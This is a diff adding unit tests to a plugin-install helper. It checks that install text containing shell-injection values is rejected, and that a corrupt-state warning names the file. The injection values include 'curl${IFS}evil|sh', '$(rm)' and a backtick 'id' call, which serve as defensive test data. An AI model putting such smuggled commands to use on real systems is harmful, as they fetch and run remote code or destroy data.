@@ -98,6 +98,15 @@ class InstallTextTest(unittest.TestCase):
         self.assertIsNone(install_command(tool("/plugin install x, 그다음 /x-setup")))
         self.assertIsNone(install_command({"id": "m", "kind": "method"}))
 
+    def test_install_text_with_shell_characters_gives_no_command(self):
+        for text in (
+            "claude plugin install x@y;curl${IFS}evil|sh",
+            "claude plugin install x@y$(rm)",
+            "/plugin install x@`id`",
+        ):
+            self.assertIsNone(install_command({"id": "x", "kind": "plugin", "install": text, "scope": "user"}), text)
+        self.assertIsNone(plugin_id("/plugin install x@`id`"))
+
 
 class InstalledPluginsTest(unittest.TestCase):
     def test_installed_plugins_reads_ids_by_scope(self):
@@ -248,6 +257,12 @@ class StateTest(unittest.TestCase):
         state, warning = load_state(self.project)
         self.assertEqual(state, empty_state())
         self.assertTrue(warning)
+
+    def test_corrupt_state_warning_says_choices_cannot_be_saved(self):
+        self.write_state("{")
+        _, warning = load_state(self.project)
+        self.assertIn(str(self.state_path), warning)
+        self.assertIn("기록하지 못한다", warning)
 
     def test_record_writes_expected_json(self):
         path = record(self.project, self.entries(), CATEGORIES, ["docs"], ["a"], ["b"], "2026-12-07")
